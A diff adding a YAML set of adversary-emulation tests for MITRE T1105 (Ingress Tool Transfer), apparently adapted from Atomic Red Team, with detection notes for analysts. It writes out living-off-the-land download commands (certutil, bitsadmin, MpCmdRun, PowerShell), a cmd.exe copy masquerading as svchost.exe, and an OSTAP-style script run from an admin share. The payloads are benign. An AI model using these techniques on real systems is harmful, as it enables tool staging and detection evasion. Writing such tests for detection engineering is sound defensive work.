@@ -1,0 +1,2386 @@
+attack_technique: T1105
+display_name: Ingress Tool Transfer
+tactics:
+  - command-and-control
+description: |
+  Adversaries bring tools and files into a compromised environment, from their own infrastructure or between hosts they control. On Windows they favour built-in or signed programs that can download (certutil, bitsadmin, PowerShell, curl, MpCmdRun, cmdl32, replace.exe and many others) because they blend in; on Linux and macOS curl, wget, scp, rsync and sftp. Files are also pushed between hosts over SMB admin shares and SSH.
+
+  Detection focuses on unusual programs making network connections and writing files, especially executables, and on transfers to or from hosts the account does not normally use.
+defenses:
+  - Egress filtering and web proxies that block uncategorised or newly registered domains.
+  - Attack surface reduction and application control rules that stop living-off-the-land binaries from downloading.
+  - Restricting admin shares and lateral SMB between workstations.
+tests:
+  - id: e5c355da-b22a-4660-bd5d-e3f12486d836
+    name: Files pushed to a remote host with rsync
+    description: Copies a folder to a remote host with rsync over SSH, as attackers stage tools on other systems.
+      Set --arg remote_host=<host> and --arg username=<user>; the test uses key-based SSH with BatchMode, so it never
+      waits for a password. It creates its own test file and removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: 0fc6e977-cb12-44f6-b263-2824ba917409
+      art_name: rsync remote file copy (push)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      local_path:
+        description: Local folder to push.
+        type: path
+        default: /tmp/simtest-rsync-push/
+      remote_path:
+        description: Remote folder to push into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: command -v rsync >/dev/null 2>&1
+        install: (command -v apt-get && apt-get -y install rsync) || (command -v yum && yum -y install rsync)
+        shell: sh
+        description: rsync is installed
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: sh
+      command: |
+        mkdir -p "#{local_path}" && echo simtest > "#{local_path}/simtest-rsync.txt" || exit 1
+        rsync -r -e "ssh -o BatchMode=yes" "#{local_path}" "#{username}@#{remote_host}:#{remote_path}" || exit 1
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -f "#{remote_path}/simtest-rsync.txt" || exit 1
+    success_criteria: rsync copies the folder and the test file exists on the remote host.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf "#{local_path}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" || true
+      verify: '[ ! -e "#{local_path}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 3f3a6382-1279-4cbc-bc94-a890da38c3a3
+    name: Files pulled from a remote host with rsync
+    description: Copies a folder from a remote host with rsync over SSH, as attackers download tools from a staging
+      server. Set --arg remote_host=<host> and --arg username=<user>; the test uses key-based SSH with BatchMode,
+      so it never waits for a password. It creates its own test file and removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: 3180f7d5-52c0-4493-9ea0-e3431a84773f
+      art_name: rsync remote file copy (pull)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      remote_path:
+        description: Remote folder to pull.
+        type: path
+        default: /tmp/simtest-adversary-rsync/
+      local_path:
+        description: Local folder to pull into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: command -v rsync >/dev/null 2>&1
+        install: (command -v apt-get && apt-get -y install rsync) || (command -v yum && yum -y install rsync)
+        shell: sh
+        description: rsync is installed
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: sh
+      command: |
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" "mkdir -p #{remote_path} && echo simtest > #{remote_path}/simtest-rsync.txt" || exit 1
+        rsync -r -e "ssh -o BatchMode=yes" "#{username}@#{remote_host}:#{remote_path}" "#{local_path}" || exit 1
+        [ -n "$(find "#{local_path}" -name simtest-rsync.txt 2>/dev/null)" ] || exit 1
+    success_criteria: rsync copies the folder and the test file exists locally.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf "#{local_path}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" || true
+      verify: '[ ! -e "#{local_path}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 4fba32f3-a904-42ac-851b-be823d9b1106
+    name: File pushed to a remote host with scp
+    description: Copies a file to a remote host with scp. Set --arg remote_host=<host> and --arg username=<user>;
+      the test uses key-based SSH with BatchMode, so it never waits for a password. It creates its own test file and
+      removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: 83a49600-222b-4866-80a0-37736ad29344
+      art_name: scp remote file copy (push)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      local_file:
+        description: Local file to push.
+        type: path
+        default: /tmp/simtest-scp-push
+      remote_path:
+        description: Remote folder to push into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: sh
+      command: |
+        echo simtest > "#{local_file}" || exit 1
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" mkdir -p "#{remote_path}" || exit 1
+        scp -o BatchMode=yes "#{local_file}" "#{username}@#{remote_host}:#{remote_path}" || exit 1
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -f "#{remote_path}/$(basename "#{local_file}")" || exit 1
+    success_criteria: scp copies the file and it exists on the remote host.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf "#{local_file}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" || true
+      verify: '[ ! -e "#{local_file}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: fb95fcc9-1b36-46dc-89fb-48df229ad489
+    name: File pulled from a remote host with scp
+    description: Copies a file from a remote host with scp. Set --arg remote_host=<host> and --arg username=<user>;
+      the test uses key-based SSH with BatchMode, so it never waits for a password. It creates its own test file and
+      removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: b9d22b9a-9778-4426-abf0-568ea64e9c33
+      art_name: scp remote file copy (pull)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      remote_file:
+        description: Remote file to pull.
+        type: path
+        default: /tmp/simtest-scp-pull
+      local_path:
+        description: Local folder to pull into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: sh
+      command: |
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" "echo simtest > #{remote_file}" || exit 1
+        mkdir -p "#{local_path}" || exit 1
+        scp -o BatchMode=yes "#{username}@#{remote_host}:#{remote_file}" "#{local_path}" || exit 1
+        [ -f "#{local_path}/$(basename "#{remote_file}")" ] || exit 1
+    success_criteria: scp copies the file and it exists locally.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf "#{local_path}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_file}" || true
+      verify: '[ ! -e "#{local_path}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_file}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 40d812ef-3b9f-4b77-a68b-e53d848d51d8
+    name: File pushed to a remote host with sftp
+    description: Copies a file to a remote host with sftp's put command. Set --arg remote_host=<host> and --arg username=<user>;
+      the test uses key-based SSH with BatchMode, so it never waits for a password. It creates its own test file and
+      removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: f564c297-7978-4aa9-b37a-d90477feea4e
+      art_name: sftp remote file copy (push)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      local_file:
+        description: Local file to push.
+        type: path
+        default: /tmp/simtest-sftp-push
+      remote_path:
+        description: Remote folder to push into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: bash
+      command: |
+        echo simtest > "#{local_file}" || exit 1
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" mkdir -p "#{remote_path}" || exit 1
+        sftp -o BatchMode=yes "#{username}@#{remote_host}:#{remote_path}" <<< $'put #{local_file}' || exit 1
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -f "#{remote_path}/$(basename "#{local_file}")" || exit 1
+    success_criteria: sftp uploads the file and it exists on the remote host.
+    cleanup:
+      shell: bash
+      command: |
+        rm -rf "#{local_file}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" || true
+      verify: '[ ! -e "#{local_file}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 77aa851c-2494-4703-97e9-190dd8a6cc93
+    name: File pulled from a remote host with sftp
+    description: Copies a file from a remote host with sftp. Set --arg remote_host=<host> and --arg username=<user>;
+      the test uses key-based SSH with BatchMode, so it never waits for a password. It creates its own test file and
+      removes the copies on both ends afterwards.
+    source:
+      type: art
+      art_guid: 0139dba1-f391-405e-a4f5-f3989f2c88ef
+      art_name: sftp remote file copy (pull)
+      changes: Uses key-based SSH with BatchMode so it runs unattended (a password prompt would hang); creates its
+        own test file and removes the copies on both ends; skipped until a remote host is set; success checks the
+        copy arrived; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      remote_file:
+        description: Remote file to pull.
+        type: path
+        default: /tmp/simtest-sftp-pull
+      local_path:
+        description: Local folder to pull into.
+        type: path
+        default: /tmp/simtest-victim-files
+    dependencies:
+      - check: '[ -n "#{remote_host}" ] && ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}"
+          true'
+        shell: sh
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: sh
+      command: |
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" "echo simtest > #{remote_file}" || exit 1
+        mkdir -p "#{local_path}" || exit 1
+        sftp -o BatchMode=yes "#{username}@#{remote_host}:#{remote_file}" "#{local_path}" || exit 1
+        [ -f "#{local_path}/$(basename "#{remote_file}")" ] || exit 1
+    success_criteria: sftp downloads the file and it exists locally.
+    cleanup:
+      shell: sh
+      command: |
+        rm -rf "#{local_path}"
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_file}" || true
+      verify: '[ ! -e "#{local_path}" ] && ! ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_file}"'
+    analyst_notes:
+      triage: rsync, scp or sftp transfers to or from hosts the account does not normally use; check the remote end
+        and the files moved.
+      false_positives: Administrators and deployment scripts copy files over SSH constantly; baseline by account and
+        destination.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 97aac5eb-a6ed-42b2-aea0-fa4ba1457e69
+    name: File downloaded with certutil -urlcache
+    description: Downloads a file with certutil's URL cache feature, a classic living-off-the-land download.
+    source:
+      type: art
+      art_guid: dd3b61dd-7bbc-48cd-ab51-49ad1a776df0
+      art_name: certutil download (urlcache)
+      changes: The download URL is pinned to a fixed ART commit instead of master; the file goes to %TEMP% instead
+        of the current folder; cleanup also removes the URL cache entry; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      local_path:
+        description: Where the file is saved.
+        type: path
+        default: '%TEMP%\simtest-license.txt'
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        cmd /c certutil -urlcache -split -f #{remote_file} "#{local_path}" || exit /b 1
+        if not exist "#{local_path}" exit /b 1
+    success_criteria: certutil downloads the file to local_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{local_path}" >nul 2>&1
+        certutil -urlcache #{remote_file} delete >nul 2>&1
+      verify: if exist "#{local_path}" (exit /b 1) else (exit /b 0)
+    analyst_notes:
+      triage: A built-in Windows binary making an HTTP request and writing a file (Sysmon 3 and 11); certutil, bitsadmin,
+        MpCmdRun and similar downloading is high fidelity.
+      false_positives: Rare; some admin scripts use certutil to fetch files.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: dbe60fff-2969-4e3c-8ae6-ba336f95b205
+    name: File downloaded with certutil -verifyctl
+    description: Downloads a file with certutil -verifyctl -split, a less known certutil download switch that writes
+      the fetched data into the current folder.
+    source:
+      type: art
+      art_guid: ffd492e3-0455-4518-9fb1-46527c9f241b
+      art_name: certutil download (verifyctl)
+      changes: The download URL is pinned to a fixed ART commit instead of master; runs in its own folder instead
+        of creating a dated folder in the current directory; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      work_folder:
+        description: Folder certutil runs in.
+        type: path
+        default: $env:TEMP\simtest-certutil
+      local_path:
+        description: Where the file is saved.
+        type: path
+        default: $env:TEMP\simtest-certutil\simtest-license.txt
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        certutil -verifyctl -split -f #{remote_file}
+        $got = Get-ChildItem | Where-Object { $_.Name -notlike "*.txt" }
+        if (-not $got) { Write-Error "certutil wrote no file (blocked?)"; exit 1 }
+        $got | Select-Object -First 1 | Move-Item -Destination "#{local_path}" -Force
+    success_criteria: certutil fetches the URL and the downloaded data is saved as local_path.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: A built-in Windows binary making an HTTP request and writing a file (Sysmon 3 and 11); certutil, bitsadmin,
+        MpCmdRun and similar downloading is high fidelity.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: a2fd5aea-3438-4e24-86f3-8d91dadc8adc
+    name: File downloaded with bitsadmin
+    description: Downloads a file through the Background Intelligent Transfer Service with bitsadmin /transfer.
+    source:
+      type: art
+      art_guid: a1921cd3-9a2d-47d5-a891-f1d0f2a7a31b
+      art_name: Windows - BITSAdmin BITS Download
+      changes: The download URL is pinned to a fixed ART commit instead of master; file name starts with simtest;
+        success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      bits_job_name:
+        description: BITS job name.
+        type: string
+        default: simtest
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      local_path:
+        description: Where the file is saved.
+        type: path
+        default: '%temp%\simtest-license.txt'
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        C:\Windows\System32\bitsadmin.exe /transfer #{bits_job_name} /Priority HIGH #{remote_file} "#{local_path}" || exit /b 1
+        if not exist "#{local_path}" exit /b 1
+    success_criteria: bitsadmin completes the job and the file exists.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{local_path}" >nul 2>&1
+      verify: |
+        if exist "#{local_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: bitsadmin /transfer or /addfile, and BITS jobs (Microsoft-Windows-Bits-Client 59/60) pointing at unusual
+        URLs.
+      false_positives: Some software updaters use BITS.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: bdb251dc-5105-4606-bc60-86b9bb155060
+    name: File downloaded with WebClient.DownloadFile
+    description: Downloads a file with System.Net.WebClient.DownloadFile from PowerShell.
+    source:
+      type: art
+      art_guid: 42dc4460-9aa6-45d3-b1a6-3955d34e1fe8
+      art_name: Windows - PowerShell Download
+      changes: The download URL is pinned to a fixed ART commit instead of master; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      destination_path:
+        description: Where the file is saved.
+        type: path
+        default: $env:TEMP\simtest-license.txt
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        (New-Object System.Net.WebClient).DownloadFile("#{remote_file}", "#{destination_path}")
+        if (-not (Test-Path "#{destination_path}")) { Write-Error "the file was not downloaded"; exit 1 }
+    success_criteria: WebClient downloads the file to destination_path.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{destination_path}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{destination_path}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: powershell.exe network connections and file writes; script block logs showing DownloadFile.
+      false_positives: Admin scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 8932fd40-7d60-47a0-9356-b3dfc1a6dac6
+    name: Script written to and run from an admin share (OSTAP-style worming)
+    description: Maps an admin share (\\localhost\C$ by default), writes a JScript file there, and runs it with cscript;
+      the script creates a second file, as the OSTAP downloader does when spreading across shares. Both files are
+      deleted at the end.
+    source:
+      type: art
+      art_guid: 2ca61766-b456-4fcf-a35a-1233685e1cad
+      art_name: OSTAP Worming Activity
+      changes: File names start with SimTest; success checks the script really ran (its output file existed) before
+        the files are deleted; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      destination_path:
+        description: Share to write to.
+        type: path
+        default: \\localhost\C$
+    execute:
+      shell: cmd
+      command: |
+        pushd #{destination_path} || exit /b 1
+        echo var fileObject = WScript.createobject("Scripting.FileSystemObject");var newfile = fileObject.CreateTextFile("SimTestFileT1105.js", true);newfile.WriteLine("This is a SimTest file for T1105. It simulates how OSTap worms across network shares and drives.");newfile.Close(); > SimTestT1105.js
+        CScript.exe SimTestT1105.js //E:JScript
+        if not exist SimTestFileT1105.js (popd & exit /b 1)
+        del SimTestT1105.js /Q >nul 2>&1
+        del SimTestFileT1105.js /Q >nul 2>&1
+        popd
+    success_criteria: The script runs from the share and creates SimTestFileT1105.js there.
+    cleanup:
+      shell: cmd
+      command: del /q "#{destination_path}\SimTestT1105.js" "#{destination_path}\SimTestFileT1105.js" >nul 2>&1
+      verify: |
+        if exist "#{destination_path}\SimTestT1105.js" exit /b 1
+        if exist "#{destination_path}\SimTestFileT1105.js" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Script files written to admin shares (C$, ADMIN$) and run with cscript or wscript.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 9c86e84f-e7f4-46c6-bc98-289782352819
+    name: Fake svchost.exe writing a file to a UNC path
+    description: Copies cmd.exe to C:\svchost.exe and uses it to write a file to \\localhost\c$, so a process named
+      svchost.exe (in the wrong folder) performs an SMB write.
+    source:
+      type: art
+      art_guid: fa5a2759-41d7-4e13-a19c-e8f28a53566f
+      art_name: svchost writing a file to a UNC path
+      changes: Output file renamed to start with simtest; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    execute:
+      shell: cmd
+      command: |
+        copy C:\Windows\System32\cmd.exe C:\svchost.exe || exit /b 1
+        C:\svchost.exe /c echo T1105 > \\localhost\c$\simtest-T1105.txt
+        if not exist C:\simtest-T1105.txt exit /b 1
+    success_criteria: The fake svchost.exe writes simtest-T1105.txt through the admin share.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "C:\simtest-T1105.txt" >nul 2>&1
+        del /q "C:\svchost.exe" >nul 2>&1
+      verify: |
+        if exist "C:\simtest-T1105.txt" exit /b 1
+        if exist "C:\svchost.exe" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: svchost.exe running from anywhere other than System32, and svchost.exe making SMB writes.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 20ce9467-b73f-4c14-92dd-38024fcb3cc9
+    name: File downloaded with Defender's MpCmdRun.exe
+    description: Uses Microsoft Defender's command-line tool MpCmdRun.exe -DownloadFile to fetch a file. Recent Defender
+      versions block this switch; that is recorded as a failure with Defender's message.
+    source:
+      type: art
+      art_guid: 815bef8b-bf91-4b67-be4c-abe4c2a94ccc
+      art_name: Download a File with Windows Defender MpCmdRun.exe
+      changes: The download URL is pinned to a fixed ART commit instead of master; finds the newest Defender platform
+        folder instead of relying on cd with a wildcard; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      local_path:
+        description: Where the file is saved.
+        type: path
+        default: '%temp%\simtest-license.txt'
+    dependencies:
+      - check: if exist "%ProgramData%\Microsoft\Windows Defender\Platform\4.18*" (exit /b 0) else (exit /b 1)
+        shell: cmd
+        description: A Defender platform folder with MpCmdRun.exe exists
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        set MP=
+        for /d %%d in ("%ProgramData%\Microsoft\Windows Defender\Platform\4.18*") do set MP=%%d
+        if not defined MP exit /b 1
+        "%MP%\MpCmdRun.exe" -DownloadFile -url #{remote_file} -path "#{local_path}"
+        if not exist "#{local_path}" exit /b 1
+    success_criteria: MpCmdRun downloads the file to local_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{local_path}" >nul 2>&1
+        del /q "%temp%\MpCmdRun.log" >nul 2>&1
+      verify: if exist "#{local_path}" (exit /b 1) else (exit /b 0)
+    analyst_notes:
+      triage: A built-in Windows binary making an HTTP request and writing a file (Sysmon 3 and 11); certutil, bitsadmin,
+        MpCmdRun and similar downloading is high fidelity.
+      false_positives: None expected; Defender itself does not use -DownloadFile.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 0108efd2-029a-4085-bbca-82764e91761c
+    name: Data downloaded through the whois protocol
+    description: Uses the whois client to connect to an attacker-controlled server on a custom port and save what
